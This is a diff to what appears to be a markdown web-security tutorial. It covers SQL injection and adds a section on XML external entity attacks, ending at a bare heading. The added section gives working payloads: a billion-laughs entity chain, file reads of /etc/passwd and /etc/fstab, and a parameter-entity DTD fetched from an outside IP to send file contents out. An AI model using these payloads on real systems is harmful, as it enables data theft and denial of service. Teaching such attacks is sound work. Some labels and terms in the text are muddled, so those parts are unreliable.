@@ -3,13 +3,13 @@
 __SQL injection__ usually occurs when you ask a user for input, like their username/userid, and instead of a name/id, the user gives you an SQL statement that you will unknowingly run on your database
 </br></br></br> 
 
-![Drag Racing](sql_injection.jpg)
+![sql injection](sql_injection.jpg)
 _Firgure 1.1_
 </br></br>
 __Explaination:__ From figure 1.1, the hacker can inject the ___malicious string___ from the client as __$user__ that can be drop all data from database, insert new data to database or get all user inforation from the database.
 
 ### <u>Example 1</u>
-![Drag Racing](sql_example.jpg)
+![example](sql_example.jpg)
 </br>
 From the example, the ___malicious string___ is `'; DROP TABLE USERS;--`. Therefore the final sql is `SELECT passwd FROM USERS WHERE uname IS ''; DROP TABLE USERS;--`, it will get password from users table with condition uname is empty string and drop users table from the database.
 
@@ -212,3 +212,160 @@ __Attacker Input__
 Robert'); DROP TABLE student; --
 ```
 The input will be treat like a normal string not query.
+
+---
+
+## XML External Entities (XXE)
+
+___XXE___  is a web security vulnerability that can cuase network resource unavailable to its intended users by temporarily or indefinitely disrupting services of a host connected to the Internet ___(DoS Attack or Denial of Service attack)___. Moreover, attacker can access to local or remote files and services, by abusing a widely available, rarely used feature in XML parsers.
+
+![xxe1](xxe1.png)
+
+__What is XML?__
+
+__XML__ stands for eXtensible Markup Language, that designed to store and transport data and be both human and machine readable.
+
+___Request___
+```PHP
+POST http://example.com/xml HTTP/1.1
+<foo>
+Hello world
+</foo>
+```
+___Request___
+```HTTP
+HTTP/1.0 200 OK
+Hello world
+```
+___foo tag___ is XML mark up
+
+__XML__ also can create a set of markup declaration that define a document type.
+
+__Example__
+
+___Request___
+```PHP
+POST http://example.com/xml HTTP/1.1
+<!DOCTYPE foo[
+    <!ELEMENT foo ANY>
+    <!ENTITY bar "World">
+]>
+<foo>
+Hello &bar
+</foo>
+```
+___Response___
+```HTTP
+HTTP/1.0 200 OK
+Hello World
+```
+When we decalre element ___"bar"___ as World, any time ___&bar___ is used. the XML parser will replace with the word "World", that we create at the first time.
+
+### __Type of XXE Attack__
++ Billion laugh attack
++ Server-side Request Forgery (SSRF) attack
+
+__<u>Billion laugh attack</u>__
+
+This attack is a type of DoS attack that is aimed at parsers of XML document. It can cause a XML parsers work overload, that can make server breakdown.
+
+__Example__
+
+___Request___
+```PHP
+POST http://example.com/xml HTTP/1.1
+<!DOCTYPE foo[
+    <!ELEMENT foo ANY>
+    <!ENTITY bar "World">
+    <!ENTITY t1 "&bar;&bar;">
+    <!ENTITY t2 "&t1;&t1;&t1;&t1;">
+    <!ENTITY t3 "&t2;&t2;&t2;&t2;&t2;">
+]>
+<foo>
+    Hello &t3
+</foo>
+```
+___Response___
+```HTTP
+HTTP/1.0 200 OK
+Hello World World World World World World World World World World World World World World World World World World World World World World World World World World World World World World World World World World World World World World World World 
+```
+From the example, XML parser can parse the request to ___Hello and World 40 times___, this might not be an huge impact to server. In contrast, if attacker use a request that contain entity, that can parse for a million or billoin time, it can cause server break down because XML parser work overload.
+
+__<u>Server-side requestr Forgery (SSRF) attack</u>__
+
+___SSFR attack___ use vulnerability of XML that is including the external source feature called Document Type definition (DTD). It can use by keyword "SYSTEM" and follow by the target uri.
+
+```HTML
+<!DOCTYPE html PUBLIC "-//W3C//DTD XHTML 1.0 Transitional//EN"
+"http://wwww3.org/TR/xhtml1/DTD/html1-transitional.dtd" [
+<!ENTITY chapter.1 SYSTEM "./chapter1.xml">
+<!ENTITY chapter.2 SYSTEM "./chapter2.xml">
+<!ENTITY chapter.3 SYSTEM "./chapter3.xml">
+<! -- And so forth -->
+]>
+<html>
+<!-- Use the entities ti load in the chapters -->
+    &chapter.1;
+    &chapter.2;
+    &chapter.3;
+</html>
+```
+
+___Attack Request___
+```HTML
+<?xml version="1.0" encoding="UTF-8"?> 
+<!DOCTYPE note [
+<!ENTITY file SYSTEM "file:////etc/passwd">
+]>
+<note>
+    <Author>Mitchell Moser</Author>
+    <Subject>Gimme the Loot</Subject>
+    <Content>&file;</Content>
+</note>
+```
+Suppose this XML input containing a reference to an external entity, that can process by a weakly configured XML parse. It will return result as the picture below.
+
+![xml](xml.png)
+
+However, it is limited for attacker by the file must not contain XML special character such as ___<, > and &___. In contrast, in PHP application, they can easily break the limitaion by using __"PHP protocol wrappers"__
+
+___Request___
+```PHP
+POST http://example.com/xml.php HTTP/1.1
+<!DOCTYPE foo[
+    <!ELEMENT foo ANY>
+    <!ENTITY bar SYSTEM
+    "php://filter/read=convert.base64-encode/resource=/etc/fstab">
+]>
+<foo>
+    &bar;
+</foo>
+```
+___Response___
+![response](xml_response.png)
+
+### __<u>Evolved XXE Attacks - Direct Feedback Channel</u>__
+Using ___"![CDATA["___ as charater data, we are also able to include som special charaters in the response message.
+
+__Target server__
+```php
+<?xml version="1.0" encoding="utf-8"?>
+<!DOCTYPE text[
+    <!ENTITY % start "<![CDATA[">
+    <!ENTITY % goodies SYSTEM "file:///etc/fstab">
+    <!ENTITY % end "]]>">
+    <!ENTITY % dtd SYSTEM "http://54.200.84.13/parameter.dtd">
+    %dtd;
+]>
+<text>@all;</text>
+```
+Target server is __http://54.200.84.13/parameter.dtd__
+
+__Parameter.dtd on attacker's server__
+```PHP
+<?xml version="1.0" encoding="utf-8"?><!ENTITY all '%start;%goodies;%end;'>
+```
+![picture](direct.png)
+
+__<u>Evolved XXE Attacks -Out of Band Channel</u>__
